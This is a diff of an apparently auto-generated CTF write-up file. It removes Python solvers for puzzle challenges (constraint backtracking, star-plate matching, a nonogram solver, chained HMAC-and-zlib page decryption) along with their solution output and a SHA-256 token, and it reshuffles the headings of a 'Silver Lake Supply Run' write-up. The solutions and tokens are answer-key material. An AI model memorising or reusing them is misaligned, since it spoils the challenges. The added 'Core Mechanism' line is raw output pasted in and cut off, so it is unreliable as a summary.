-    row_used = [set() for _ in range(n)]
-    col_used = [set() for _ in range(n)]
-    for r, c, v in givens:
-        grid[r][c] = v
-        row_used[r].add(v)
-        col_used[c].add(v)
-
-    solutions = []
-
-    def bt(pos):
-        if pos == n * n:
-            # verify all sums
-            for r1, c1, r2, c2, s in sums:
-                if grid[r1][c1] + grid[r2][c2] != s:
-                    return
-            solutions.append([row[:] for row in grid])
-            return
-        r, c = divmod(pos, n)
-        if grid[r][c] != 0:
-            bt(pos + 1)
-            return
-        for v in range(1, n + 1):
-            if v in row_used[r] or v in col_used[c]:
-                continue
-            ok = True
-            for (nr, nc), s in adj.get((r, c), []):
-                if grid[nr][nc] != 0 and grid[nr][nc] + v != s:
-                    ok = False
-                    break
-            if not ok:
-                continue
-            grid[r][c] = v
-            row_used[r].add(v)
-            col_used[c].add(v)
-            bt(pos + 1)
-            row_used[r].remove(v)
-            col_used[c].remove(v)
-            grid[r][c] = 0
-
-    bt(0)
-    return solutions
-
-def solve_procession(rec):
-    n = rec["residents"]
-    offsets = rec["offsets"]
-    # pos[a] + d == pos[b]
-    solutions = []
-    # Build adjacency
-    adj = {}
-    for a, b, d in offsets:
-        adj.setdefault(a, []).append((b, d))
-        adj.setdefault(b, []).append((a, -d))
-
-    # Since it's small (n=8), exact permutation/backtracking
-    pos = [-1] * n
-    used = [False] * n
-
-    def bt(a):
-        if a == n:
-            order = [0] * n
-            for resident, p in enumerate(pos):
-                order[p] = resident
-            for x, y, d in offsets:
-                if pos[y] - pos[x] != d:
-                    return
-            solutions.append(order)
-            return
-        if pos[a] != -1:
-            bt(a + 1)
-            return
-        for p in range(n):
-            if used[p]:
-                continue
-            # propagate from a=p
-            assigned = {}
-            stack = [(a, p)]
-            ok = True
-            while stack and ok:
-                u, pu = stack.pop()
-                if not (0 <= pu < n):
-                    ok = False
-                    break
-                if pos[u] != -1:
-                    if pos[u] != pu:
-                        ok = False
-                    continue
-                if u in assigned:
-                    if assigned[u] != pu:
-                        ok = False
-                    continue
-                if used[pu] or pu in assigned.values():
-                    ok = False
-                    break
-                assigned[u] = pu
-                for v, d in adj.get(u, []):
-                    stack.append((v, pu + d))
-            if ok:
-                for u, pu in assigned.items():
-                    pos[u] = pu
-                    used[pu] = True
-                bt(a + 1)
-                for u, pu in assigned.items():
-                    pos[u] = -1
-                    used[pu] = False
-
-    bt(0)
-    return solutions
-
-def solve_witness(rec):
-    n = rec["witnesses"]
-    counts = rec["counts"]
-    anchors = rec["anchors"]
-    assign = [None] * n
-    for idx, val in anchors:
-        assign[idx] = val
-
-    solutions = []
-
-    def check_partial():
-        for grp, target in counts:
-            ones = 0
-            unknown = 0
-            for v in grp:
-                if assign[v] is None:
-                    unknown += 1
-                else:
-                    ones += assign[v]
-            if ones > target or ones + unknown < target:
-                return False
-        return True
-
-    def bt():
-        # Unit propagation loop
-        changed_vars = []
-        ok = True
-        while True:
-            progressed = False
-            for grp, target in counts:
-                ones = 0
-                unk = []
-                for v in grp:
-                    if assign[v] is None:
-                        unk.append(v)
-                    else:
-                        ones += assign[v]
-                if ones > target or ones + len(unk) < target:
-                    ok = False
-                    break
-                if unk:
-                    if ones == target:
-                        for v in unk:
-                            assign[v] = 0
-                            changed_vars.append(v)
-                        progressed = True
-                    elif ones + len(unk) == target:
-                        for v in unk:
-                            assign[v] = 1
-                            changed_vars.append(v)
-                        progressed = True
-            if not ok or not progressed:
-                break
-
-        if ok:
-            try:
-                nxt = assign.index(None)
-            except ValueError:
-                solutions.append(assign[:])
-                nxt = None
-            if nxt is not None:
-                for val in (0, 1):
-                    assign[nxt] = val
-                    bt()
-                    assign[nxt] = None
-
-        for v in changed_vars:
-            assign[v] = None
-
-    bt()
-    return solutions
-
-def keystream(key: bytes, page_num: int, length: int) -> bytes:
-    out = bytearray()
-    counter = 0
-    while len(out) < length:
-        msg = struct.pack(">HI", page_num, counter)
-        out.extend(hmac.new(key, msg, hashlib.sha256).digest())
-        counter += 1
-    return bytes(out[:length])
-
-def decrypt_page(prev_answer: str, salt: bytes, page_num: int, b64_body: str, expected_sha256: str):
-    key = hashlib.sha256(prev_answer.encode("utf-8") + salt).digest()
-    ct = base64.b64decode(b64_body)
-    ks = keystream(key, page_num, len(ct))
-    comp = bytes(a ^ b for a, b in zip(ct, ks))
-    pt = zlib.decompress(comp)
-    got_sha = hashlib.sha256(pt).hexdigest()
-    return pt, got_sha, got_sha == expected_sha256
-
-def main():
-    controls, census, notebook, pages, bodies = load_artifact(CSV_PATH)
-    print(f"Controls: {controls}")
-    print(f"Census count: {len(census)}")
-    print(f"Notebook: {json.dumps(notebook)}")
-    print(f"Pages: {sorted(pages.keys())} (total {len(pages)})")
-    print(f"Bodies: {sorted(bodies.keys())} (total {len(bodies)})")
-    for pnum in sorted(bodies.keys()):
-        chunks = bodies[pnum]
-        if len(chunks) != 1:
-            print(f"  Page {pnum} has {len(chunks)} chunks: {sorted(chunks.keys())}")
-
-    sol0 = solve_latin_square(census[0])
-    print(f"\nCensus 0 (Bunkroom table) solutions: {len(sol0)}")
-    for s in sol0:
-        print(" ", s)
-
-    sol1 = solve_procession(census[1])
-    print(f"\nCensus 1 (Procession line) solutions: {len(sol1)}")
-    for s in sol1:
-        print(" ", s)
-
-    sol2 = solve_witness(census[2])
-    print(f"\nCensus 2 (Witness groups) solutions: {len(sol2)}")
-    for s in sol2:
-        print(" ", s)
-
-    if len(sol0) == 1 and len(sol1) == 1 and len(sol2) == 1:
-        answers = [sol0[0], sol1[0], sol2[0]]
-        canon = json.dumps(answers, separators=(",", ":"), ensure_ascii=True)
-        token = hashlib.sha256(canon.encode("ascii")).hexdigest()
-        print("\nCanonical JSON:", canon)
-        print("Native token (SHA-256):", token)
-
-        salt = bytes.fromhex(notebook["salt"])
-        p1_b64 = "".join(bodies[1][k] for k in sorted(bodies[1]))
-        try:
-            pt, sha, ok = decrypt_page(token, salt, 1, p1_b64, pages[1]["sha256"])
-            print(f"\nPage 1 decrypt OK={ok}, sha={sha}")
-            if ok:
-                print("--- PAGE 1 PLAINTEXT ---")
-                print(pt.decode("utf-8"))
-        except Exception as e:
-            print(f"\nPage 1 decrypt FAILED: {e}")
-
-if __name__ == "__main__":
-    main()
-```
-
-### `solve_page01.py`
-```python
-import json
-import numpy as np
-from scipy.spatial import cKDTree
-from notebook_lib import decrypt_and_save, PT_DIR
-
-data = json.loads((PT_DIR / "page_01.txt").read_text())
-cat = data["evidence"][0]["json"]["stars"]
-plate = data["evidence"][1]["json"]
-
-cat_ids = [s[0] for s in cat]
-cat_xy = np.array([[s[1], s[2]] for s in cat], dtype=np.float64)
-id_to_idx = {sid: i for i, sid in enumerate(cat_ids)}
-
-det_xy = np.array(plate["detected_stars"], dtype=np.float64)
-fid_xy = np.array(plate["fiducials"], dtype=np.float64)
-cand_ids = plate["possible_fiducial_ids"]
-cand_xy = np.array([cat_xy[id_to_idx[sid]] for sid in cand_ids], dtype=np.float64)
-smin, smax = plate["scale_bounds"]
-tol = plate["matching_tolerance"]
-
-print(f"Catalog: {len(cat_ids)}, Detected: {len(det_xy)}, Fiducials: {len(fid_xy)}, Candidates: {len(cand_ids)}")
-
-# Distance between fiducials 0 and 1
-d_f = np.linalg.norm(fid_xy[1] - fid_xy[0])
-# Pairwise distance matrix for candidates
-diff_c = cand_xy[:, None, :] - cand_xy[None, :, :]
-dist_c = np.linalg.norm(diff_c, axis=-1)
-
-cand_tree = cKDTree(cand_xy)
-det_tree = cKDTree(det_xy)
-
-best = []
-# Compute transform from (p0, p1) -> (f0, f1) using complex numbers:
-# z_f = a * z_p + b
-zf0 = complex(*fid_xy[0])
-zf1 = complex(*fid_xy[1])
-dzf = zf1 - zf0
-
-for flip in (False, True):
-    c_xy = cand_xy.copy()
-    if flip:
-        c_xy[:, 1] = -c_xy[:, 1]
-    c_z = c_xy[:, 0] + 1j * c_xy[:, 1]
-    # Check candidate pairs whose distance gives scale in bounds
-    mask = (dist_c > 0)
-    scales = np.where(mask, d_f / np.where(mask, dist_c, 1.0), 0.0)
-    i_idx, j_idx = np.where((scales >= smin) & (scales <= smax))
-    # Map fiducials 0,1 to i,j
-    dzc = c_z[j_idx] - c_z[i_idx]
-    a = dzf / dzc  # shape (M,)
-    b = zf0 - a * c_z[i_idx]
-    # Test against fid_xy[2]
-    # Wait: faster to check all remaining fiducials via inverse transform into c_xy space!
-    # p = (f - b) / a
-    for k in range(len(i_idx)):
-        ak = a[k]
-        bk = b[k]
-        # Inverse map fiducials to candidate space
-        pf = (fid_xy[:, 0] + 1j * fid_xy[:, 1] - bk) / ak
-        pf_xy = np.column_stack([pf.real, pf.imag])
-        # Distance tolerance in candidate space is tol / |ak|
-        inv_tol = tol / abs(ak)
-        dists, idxs = cKDTree(c_xy).query(pf_xy) if False else (None, None)
-        # Direct numpy distance for fiducials 2,3,4
-        ok = True
-        matched_f = [i_idx[k], j_idx[k]]
-        for fi in range(2, len(fid_xy)):
-            d2 = (c_xy[:, 0] - pf_xy[fi, 0])**2 + (c_xy[:, 1] - pf_xy[fi, 1])**2
-            mi = int(np.argmin(d2))
-            if d2[mi] > (inv_tol + 0.05)**2:
-                ok = False
-                break
-            matched_f.append(mi)
-        if not ok or len(set(matched_f)) != 5:
-            continue
-        # Refine with Procrustes/similarity LSQ on the 5 fiducials!
-        P = c_xy[matched_f]
-        Pz = P[:, 0] + 1j * P[:, 1]
-        Fz = fid_xy[:, 0] + 1j * fid_xy[:, 1]
-        A = np.column_stack([Pz, np.ones(len(Pz))])
-        sol, _, _, _ = np.linalg.lstsq(A, Fz, rcond=None)
-        ar, br = sol
-        scale_r = abs(ar)
-        if not (smin <= scale_r <= smax):
-            continue
-        # Project all catalog stars
-        cat_z = cat_xy[:, 0] + (-1j if flip else 1j) * cat_xy[:, 1]
-        proj = ar * cat_z + br
-        proj_xy = np.column_stack([proj.real, proj.imag])
-        dists, det_idx = det_tree.query(proj_xy)
-        hits = np.where(dists <= tol)[0]
-        # Count unique detected stars matched
-        best.append((len(hits), flip, scale_r, ar, br, matched_f, hits, dists[hits], det_idx[hits]))
-
-best.sort(key=lambda x: -x[0])
-print(f"Candidate fits passing all 5 fiducials: {len(best)}")
-for entry in best[:5]:
-    nhits, flip, scale_r, ar, br, matched_f, hits, hdists, hdet = entry
-    fids = sorted(cand_ids[m] for m in matched_f)
-    print(f"  hits={nhits}, unique_det={len(set(hdet))}, flip={flip}, scale={scale_r:.6f}, max_err={hdists.max():.4f}, fids={fids}")
-
-if best:
-    nhits, flip, scale_r, ar, br, matched_f, hits, hdists, hdet = best[0]
-    fid_set = set(cand_ids[m] for m in matched_f)
-    # Check if any fiducial is also in hits
-    hit_ids = [cat_ids[i] for i in hits]
-    print("Overlap between hits and fids:", fid_set.intersection(hit_ids))
-    # Refine LSQ on all hits + fids!
-    all_cat_idx = list(hits) + [id_to_idx[cand_ids[m]] for m in matched_f]
-    all_det_xy = np.vstack([det_xy[hdet], fid_xy])
-    P = cat_xy[all_cat_idx].copy()
-    if flip:
-        P[:, 1] = -P[:, 1]
-    Pz = P[:, 0] + 1j * P[:, 1]
-    Fz = all_det_xy[:, 0] + 1j * all_det_xy[:, 1]
-    A = np.column_stack([Pz, np.ones(len(Pz))])
-    sol, _, _, _ = np.linalg.lstsq(A, Fz, rcond=None)
-    ar, br = sol
-    scale_r = abs(ar)
-    rot_deg = np.degrees(np.angle(ar))
-    print(f"Refined: flip={flip}, scale={scale_r:.8f}, rot={rot_deg:.6f} deg, tx={br.real:.4f}, ty={br.imag:.4f}")
-    # Re-query all catalog stars
-    cat_z = cat_xy[:, 0] + (-1j if flip else 1j) * cat_xy[:, 1]
-    proj = ar * cat_z + br
-    proj_xy = np.column_stack([proj.real, proj.imag])
-    dists, det_idx = det_tree.query(proj_xy)
-    final_hits = np.where(dists <= tol)[0]
-    # Also check near-misses between tol and tol+10
-    near = np.where((dists > tol) & (dists <= tol + 10))[0]
-    print(f"Final hits (<= {tol}): {len(final_hits)}, unique det: {len(set(det_idx[final_hits]))}")
-    print(f"Max err of hits: {dists[final_hits].max():.4f}")
-    if len(near):
-        print(f"Near misses ({tol}..{tol+10}): {[(cat_ids[i], round(float(dists[i]), 3)) for i in near[:10]]}")
-    # Verify fiducial errors
-    Pf = cat_xy[[id_to_idx[cand_ids[m]] for m in matched_f]].copy()
-    if flip:
-        Pf[:, 1] = -Pf[:, 1]
-    Pfz = ar * (Pf[:, 0] + 1j * Pf[:, 1]) + br
-    ferrs = np.abs(Pfz - (fid_xy[:, 0] + 1j * fid_xy[:, 1]))
-    print(f"Fiducial errors: {[round(float(e), 4) for e in ferrs]}")
-
-    # Check if there's any duplicate det_idx
-    from collections import Counter
-    dc = Counter(det_idx[final_hits])
-    dups = {k: v for k, v in dc.items() if v > 1}
-    print("Duplicate det_idx:", dups)
-
-    star_ids = sorted(cat_ids[i] for i in final_hits)
-    fid_ids = sorted(fid_set)
-    # Remove any fiducial from star_ids? Let's check first!
-    assert len(star_ids) == 42 and len(fid_ids) == 5, f"counts: {len(star_ids)}, {len(fid_ids)}"
-    answer = ",".join(star_ids) + "|" + ",".join(fid_ids)
-    print("\nANSWER:", answer)
-    text, sha = decrypt_and_save(2, answer)
-    print(f"\nPAGE 2 DECRYPT OK! sha={sha}")
-    print(text)
-```
-
-### `solve_page02.py`
-```python
-import json
-from functools import lru_cache
-from notebook_lib import decrypt_and_save, PT_DIR
-
-data = json.loads((PT_DIR / "page_02.txt").read_text())
-clues = data["evidence"][0]["json"]
-N = clues["size"]
-rows_spec = clues["rows"]
-cols_spec = clues["columns"]
-q_targets = clues["quadrants"]  # TL, TR, BL, BR
-d_targets = clues["diagonals"]  # main, anti
-
-def expand_patterns(spec):
-    runs = spec["runs"]
-    total = spec["total"]
-    null_idxs = [i for i, r in enumerate(runs) if r is None]
-    if not null_idxs:
-        return [tuple(runs)]
-    known_sum = sum(r for r in runs if r is not None)
-    rem = total - known_sum
-    assert len(null_idxs) == 2
-    pats = []
-    for a in range(1, rem):
-        b = rem - a
-        r = list(runs)
-        r[null_idxs[0]] = a
-        r[null_idxs[1]] = b
-        # Quick feasibility check: sum + len - 1 <= N
-        if total + len(r) - 1 <= N:
-            pats.append(tuple(r))
-    return pats
-
-row_pats = [expand_patterns(s) for s in rows_spec]
-col_pats = [expand_patterns(s) for s in cols_spec]
-print("Max row pat options:", max(len(p) for p in row_pats), "Max col pat options:", max(len(p) for p in col_pats))
-
-def line_propagate_single(runs, line):
-    # line is tuple of N ints: -1 unknown, 0 empty, 1 filled
-    # Returns (can_be_0_mask, can_be_1_mask) or None if infeasible
-    m = len(runs)
-    # Build prefix sums of line? Simple DP with bitmasks
-    # dp_fwd[k][j] = can place first k runs ending strictly before position j (with gap if k>0, so j is start of next run or end)
-    # Better: state (i, k) where i in 0..N is number of cells placed, k in 0..m is runs placed.
-    # To avoid trailing empty complexity, when placing run k at [s, s+r), require s+r <= N and if k < m-1 require cell s+r != 1 (so next starts at s+r+1).
-    # Actually forward DP using ints: can_start_empty[i] etc.
-    # Classic fast O(N*m) nonogram propagator:
-    # Let's represent line as two ints: must1, must0
-    must1 = [1 if v == 1 else 0 for v in line]
-    must0 = [1 if v == 0 else 0 for v in line]
-    # prefix sum of must1 and must0 for O(1) range checks
-    p1 = [0] * (N + 1)
-    p0 = [0] * (N + 1)
-    for i in range(N):
-        p1[i+1] = p1[i] + must1[i]
-        p0[i+1] = p0[i] + must0[i]
-
-    def can_fill(a, b):
-        return p0[b] == p0[a]
-    def can_empty(a, b):
-        return p1[b] == p1[a]
-
-    # fwd[k][i]: bool, first k runs fit in [0, i)
-    fwd = [[False] * (N + 1) for _ in range(m + 1)]
-    fwd[0][0] = True
-    for i in range(1, N + 1):
-        fwd[0][i] = fwd[0][i-1] and (line[i-1] != 1)
-    for k in range(1, m + 1):
-        r = runs[k - 1]
-        for i in range(r, N + 1):
-            # either cell i-1 is empty (only allowed if k < m or trailing empties allowed - always allowed!)
-            ok = False
-            if line[i-1] != 1 and fwd[k][i-1]:
-                ok = True
-            # or run k ends exactly at i: occupies [i-r, i)
-            if not ok and can_fill(i - r, i):
-                if k == 1:
-                    if can_empty(0, i - r):
-                        ok = True
-                else:
-                    if i - r - 1 >= 0 and line[i - r - 1] != 1 and fwd[k-1][i - r - 1]:
-                        ok = True
-            fwd[k][i] = ok
-
-    if not fwd[m][N]:
-        return None
-
-    # bwd[k][i]: bool, runs k..m-1 fit in [i, N)
-    bwd = [[False] * (N + 1) for _ in range(m + 1)]
-    bwd[m][N] = True
-    for i in range(N - 1, -1, -1):
-        bwd[m][i] = bwd[m][i+1] and (line[i] != 1)
-    for k in range(m - 1, -1, -1):
-        r = runs[k]
-        for i in range(N - r, -1, -1):
-            ok = False
-            if line[i] != 1 and bwd[k][i+1]:
-                ok = True
-            if not ok and can_fill(i, i + r):
-                if k == m - 1:
-                    if can_empty(i + r, N):
-                        ok = True
-                else:
-                    if i + r + 1 <= N and line[i + r] != 1 and bwd[k+1][i + r + 1]:
-                        ok = True
-            bwd[k][i] = ok
-
-    can0 = 0
-    can1 = 0
-    # A cell i can be 0 if some k splits at i: fwd[k][i] and bwd[k][i+1]
-    for i in range(N):
-        if line[i] != 1:
-            for k in range(m + 1):
-                if fwd[k][i] and bwd[k][i+1]:
-                    can0 |= (1 << i)
-                    break
-    # A cell i can be 1 if some run k can be placed at [s, s+r) covering i
-    for k in range(m):
-        r = runs[k]
-        for s in range(N - r + 1):
-            e = s + r
-            if not can_fill(s, e):
-                continue
-            left_ok = can_empty(0, s) if k == 0 else (s - 1 >= 0 and line[s-1] != 1 and fwd[k][s-1])
-            if not left_ok:
-                continue
-            right_ok = can_empty(e, N) if k == m - 1 else (e + 1 <= N and line[e] != 1 and bwd[k+1][e+1])
-            if not right_ok:
-                continue
-            # All cells in [s, e) can be 1
-            can1 |= ((1 << r) - 1) << s
-    return can0, can1
-
-def propagate_line(pats, line):
-    # Returns (new_line, valid_pats) or None
-    total_c0 = 0
-    total_c1 = 0
-    new_pats = []
-    for p in pats:
-        res = line_propagate_single(p, line)
-        if res is not None:
-            new_pats.append(p)
-            total_c0 |= res[0]
-            total_c1 |= res[1]
-    if not new_pats:
-        return None
-    new_line = list(line)
-    for i in range(N):
-        b0 = (total_c0 >> i) & 1
-        b1 = (total_c1 >> i) & 1
-        if not b0 and not b1:
-            return None
-        if b0 and not b1:
-            new_line[i] = 0
-        elif b1 and not b0:
-            new_line[i] = 1
-    return new_line, new_pats
-
-def check_extra_counts(grid):
-    half = N // 2
-    # quadrants: TL, TR, BL, BR
-    qs = [
-        (0, half, 0, half, q_targets[0]),
-        (0, half, half, N, q_targets[1]),
-        (half, N, 0, half, q_targets[2]),
-        (half, N, half, N, q_targets[3]),
-    ]
-    changed = False
-    for r0, r1, c0, c1, target in qs:
-        ones = 0
-        unk = []
-        for r in range(r0, r1):
-            for c in range(c0, c1):
-                v = grid[r][c]
-                if v == 1: ones += 1
-                elif v == -1: unk.append((r, c))
-        if ones > target or ones + len(unk) < target:
-            return None, False
-        if unk and ones == target:
-            for r, c in unk: grid[r][c] = 0
-            changed = True
-        elif unk and ones + len(unk) == target:
-            for r, c in unk: grid[r][c] = 1
-            changed = True
-    # diagonals
-    for is_anti, target in ((False, d_targets[0]), (True, d_targets[1])):
-        ones = 0
-        unk = []
-        for i in range(N):
-            c = (N - 1 - i) if is_anti else i
-            v = grid[i][c]
-            if v == 1: ones += 1
-            elif v == -1: unk.append((i, c))
-        if ones > target or ones + len(unk) < target:
-            return None, False
-        if unk and ones == target:
-            for r, c in unk: grid[r][c] = 0
-            changed = True
-        elif unk and ones + len(unk) == target:
-            for r, c in unk: grid[r][c] = 1
-            changed = True
-    return grid, changed
-
-def propagate_all(grid, rpats, cpats):
-    grid = [row[:] for row in grid]
-    rpats = [list(p) for p in rpats]
-    cpats = [list(p) for p in cpats]
-    dirty_r = set(range(N))
-    dirty_c = set(range(N))
-    while dirty_r or dirty_c:
-        while dirty_r:
-            r = dirty_r.pop()
-            line = grid[r]
-            res = propagate_line(rpats[r], line)
-            if res is None:
-                return None
-            new_line, np = res
-            rpats[r] = np
-            for c in range(N):
-                if new_line[c] != line[c]:
-                    grid[r][c] = new_line[c]
-                    dirty_c.add(c)
-        while dirty_c:
-            c = dirty_c.pop()
-            line = [grid[r][c] for r in range(N)]
-            res = propagate_line(cpats[c], line)
-            if res is None:
-                return None
-            new_line, np = res
-            cpats[c] = np
-            for r in range(N):
-                if new_line[r] != line[r]:
-                    grid[r][c] = new_line[r]
-                    dirty_r.add(r)
-        # Check quadrants and diagonals
-        res_g, changed = check_extra_counts(grid)
-        if res_g is None:
-            return None
-        if changed:
-            dirty_r.update(range(N))
-            dirty_c.update(range(N))
-    return grid, rpats, cpats
-
-solutions = []
-nodes = 0
-
-def solve(grid, rpats, cpats):
-    global nodes
-    nodes += 1
-    res = propagate_all(grid, rpats, cpats)
-    if res is None:
-        return
-    grid, rpats, cpats = res
-    # Find unknown cell
-    unk = [(r, c) for r in range(N) for c in range(N) if grid[r][c] == -1]
-    if not unk:
-        solutions.append(grid)
-        return
-    # Heuristic: choose cell in row/col with fewest unknowns or smallest pat count
-    # Also check if any row/col has multiple pattern options and try probing
-    best_cell = None
-    best_score = 10**9
-    for r, c in unk:
-        # prefer cells with high constraint
-        score = len(rpats[r]) * len(cpats[c])
-        if score < best_score:
-            best_score = score
-            best_cell = (r, c)
-    r, c = best_cell
-    for val in (1, 0):
-        g2 = [row[:] for row in grid]
-        g2[r][c] = val
-        solve(g2, rpats, cpats)
-        if len(solutions) >= 2:
-            return
-
-init_grid = [[-1] * N for _ in range(N)]
-# First report propagation progress
-res0 = propagate_all(init_grid, row_pats, col_pats)
-assert res0 is not None
-g0, rp0, cp0 = res0
-known = sum(1 for r in range(N) for c in range(N) if g0[r][c] != -1)
-print(f"After initial propagation: {known}/{N*N} cells known!")
-print("Remaining row pat counts:", [len(p) for p in rp0])
-print("Remaining col pat counts:", [len(p) for p in cp0])
-
-solve(g0, rp0, cp0)
-print(f"Solutions found: {len(solutions)} (nodes={nodes})")
-if solutions:
-    sol = solutions[0]
-    # Full verification
-    def get_runs(line):
-        runs = []
-        cur = 0
-        for v in line:
-            if v == 1: cur += 1
-            elif cur:
-                runs.append(cur)
-                cur = 0
-        if cur: runs.append(cur)
-        return runs
-
-    for r in range(N):
-        gr = get_runs(sol[r])
-        spec = rows_spec[r]
-        assert sum(gr) == spec["total"] and len(gr) == len(spec["runs"])
-        for a, b in zip(gr, spec["runs"]):
-            if b is not None: assert a == b
-    for c in range(N):
-        gc = get_runs([sol[r][c] for r in range(N)])
-        spec = cols_spec[c]
-        assert sum(gc) == spec["total"] and len(gc) == len(spec["runs"])
-        for a, b in zip(gc, spec["runs"]):
-            if b is not None: assert a == b
-    half = N // 2
-    qs = [
-        sum(sol[r][c] for r in range(half) for c in range(half)),
-        sum(sol[r][c] for r in range(half) for c in range(half, N)),
-        sum(sol[r][c] for r in range(half, N) for c in range(half)),
-        sum(sol[r][c] for r in range(half, N) for c in range(half, N)),
-    ]
-    assert qs == q_targets, f"quadrants {qs} != {q_targets}"
-    ds = [sum(sol[i][i] for i in range(N)), sum(sol[i][N-1-i] for i in range(N))]
-    assert ds == d_targets, f"diags {ds} != {d_targets}"
-    print("ALL NONOGRAM CONSTRAINTS VERIFIED!")
-
-    answer = "".join(str(sol[r][c]) for r in range(N) for c in range(N))
-    print(f"Answer len={len(answer)}")
-    text, sha = decrypt_and_save(3, answer)
-    print(f"\nPAGE 3 DECRYPT OK! sha={sha}")
-    print(text)
-```
-
-### census-output.txt
-```text
-=== CENSUS 0: BUNKROOM TABLE ===
-Unique solutions: 1
-2 4 1 5 3
-3 5 2 1 4
-1 3 5 4 2
-4 1 3 2 5
-5 2 4 3 1
-
-=== CENSUS 1: PROCESSION LINE ===
-Unique solutions: 1
-Order: [5, 1, 2, 3, 4, 0, 6, 7]
-
-=== CENSUS 2: WITNESS GROUPS ===
-Unique solutions: 1
-Assignment: [1, 0, 1, 0, 1, 1, 0, 1, 0, 1, 0, 1, 0]
-
-=== NATIVE TOKEN ===
-All census constraints: VERIFIED
-SHA256: 09515f1c3c5aa28218aafb219a984771dfd48db47aefb7c889b13182fbaa50fe
-```
-
-## Evidence & Screenshots
-- Csv Census Inspection (`./evidence/seraphite-headcount/01-csv-census-inspection.png`)
-- Census Solutions Native Token (`./evidence/seraphite-headcount/02-census-solutions-native-token.png`)
-- Notebook Replay Final Flag (`./evidence/seraphite-headcount/03-notebook-replay-final-flag.png`)
+**Core Mechanism:** === CENSUS 0: BUNKROOM TABLE === Unique solutions: 1 2 4 1 5 3 3 5 2 1 4 1 3 5 4 2 4 1 3 2 5 5 2 4 3 1 === CENSUS 1: PROCESSION LINE === Unique solutions: 1 Order: [5, 1, 2, 3, 4, 0, 6, 7] === CENSUS 2: WITNESS GROUPS === Unique solutions: 1 Assignment: [1, 0, 1, 0, 1, 1, 0, 1, 0, 1, 0, 1, 0] === NATIVE TOKEN === All census constraints: VERIFIED SHA256: 09515f1c3c5aa28218aafb219a984771dfd48db47
+
+## Chronological Investigation & Execution
+### Step 1: Execution
+Recover the hidden dispatch and verify the final flag for Seraphite Headcount.
 
 ## Verified Flag
 ```text
@@ -8077,24 +7547,18 @@ Automated stage-by-stage verification and hash checking ensured exact recovery o
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/silver%20lake%20supply%20run)
 
-## Challenge Overview & Triage
-Silver Lake Supply Run is a two-stage, hash-chained algorithmic and cryptographic puzzle relay. Each unlocked record must be solved accurately so its canonical answer derives the stream-cipher key that decrypts the next stage: 1. Stage 1 (`W01`–`W43` → `W44`): 43 chained JSON algorithmic records decrypting via a `BLAKE2s` counter-mode stream cipher keyed by `SHA-256(compact_canonical_json(previous_result))`, culminating in an ASCII archive token (`W44`). 2.
+## Triage & Core Vulnerability Summary
+**Silver Lake Supply Run** is a two-stage, hash-chained algorithmic and cryptographic puzzle relay. Each unlocked record must be solved accurately so its canonical answer derives the stream-cipher key that decrypts the next stage: 1. **Stage 1 (`W01`–`W43` → `W44`):** 43 chained JSON algorithmic records decrypting via a `BLAKE2s` counter-mode stream cipher keyed by `SHA-256(compact_canonical_json(previous_result))`, culminating in an ASCII archive token (`W44`). 2.
 
-Inspecting the uploaded JSON file revealed five top-level keys: `title`, `register`, `first_docket`, `remaining_dockets` (43 entries), and `sealed_archive`. The `register` object documented the exact Stage 1 decryption specification: The `sealed_archive.descriptor` object documented the exact archive restoration specification: - `token_encoding`: `ASCII text` - `key`: `SHA256(token)` - `nonce`: `1c0bb37de49280c0df156f9f029c3742` - `stream`: `HMAC-SHA256(key, nonce || uint32 big-endian counter starting at zero), concatenated and truncated` - `operation`: `XOR ciphertext with stream; zlib inflate` - `sha256`:...
+Inspecting the uploaded JSON file revealed five top-level keys: `title`, `register`, `first_docket`, `remaining_dockets` (43 entries), and `sealed_archive`. The `register` object documented the exact Stage 1 decryption specification: The `sealed_archive.descriptor` object documented the exact archive restoration specification: - `token_encoding`: `ASCII text` - `key`: `SHA256(token)` - `nonce`: `1c0bb37de49280c0df156f9f029c3742` - `stream`: `HMAC-SHA256(key, nonce || uint32 big-endian counter starting at zero), concatenated and truncated` - `operation`: `XOR ciphertext with stream; zlib...
 
-## Core Mechanism / Vulnerability / Math
-The challenge enforces strict sequential dependency across three cryptographic layers: 1. Stage 1 (`BLAKE2s` Counter Stream): For docket $i$, the key is computed strictly from the canonical JSON serialization of docket $i-1$'s result (`json.dumps(result, separators=(',', ':'), ensure_ascii=True).encode('ascii')`). Even formatting differences (extra spaces, non-canonical ordering) or off-by-one answers produce an invalid keystream and fail the `digest` check immediately. 2.
+**Core Mechanism:** The challenge enforces strict sequential dependency across three cryptographic layers: 1. **Stage 1 (`BLAKE2s` Counter Stream):** For docket i, the key is computed strictly from the canonical JSON serialization of docket i-1's result (`json.dumps(result, separators=(',', ':'), ensure_ascii=True).encode('ascii')`). Even formatting differences (extra spaces, non-canonical ordering) or off-by-one answers produce an invalid keystream and fail the `digest` check immediately. 2.
 
-## Step-by-Step Execution
-1. Build Stage 1 decryption helper (`crypto.py`).: Implemented `key_from_result()` and `decrypt_docket()` strictly matching the `register` specification, including automatic SHA-256 verification against `entry["digest"]`.
-2. Solve Stage 1 dockets `W01` through `W43` sequentially.: Each docket's solution was passed to `decrypt_docket()` to unlock and digest-verify the next docket. Dockets `W14`–`W43` were saved locally as `w14.json`–`w43.json`, and the final unlocked record was saved to `w44.txt`.
-3. Restore the sealed Stage 2 archive (`restore.py`).: Because passing the 134 KB base64 payload inline on the command line exceeded shell argument limits (`argument list too long`), the script read the payload directly from disk. Decryption produced `Silver Lake Supply Run.txt` with exact SHA-256 verification:
-4. Solve Stage 2 dispatch header and build `ws.py`.: Solving the 57-layer dispatch DP in `Silver Lake Supply Run.txt` yielded optimal reward `9804` and dispatch string: This unlocked batch 1 (`s01.json`) via `dec_ws()` in `ws.py`.
-5. Solve Stage 2 batches `s01.json` through `s18.json` sequentially.: Each batch contained two records whose answers were joined by `\n` to derive the `SHAKE256` stream for the next batch:
-6. Decrypt line 19 (`s19.txt`) and recover the flag.: Passing the `s18` answers into `save_next(19, answers)` decrypted the final 37-byte plaintext file `s19.txt`.
+## Chronological Investigation & Execution
+### Step 1: Build Stage 1 decryption helper (`crypto.py`).
+Implemented `key_from_result()` and `decrypt_docket()` strictly matching the `register` specification, including automatic SHA-256 verification against `entry["digest"]`.
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`solve.py`):*
 ```python
 import sys
 import json
@@ -8360,7 +7824,12 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### archive-output.txt
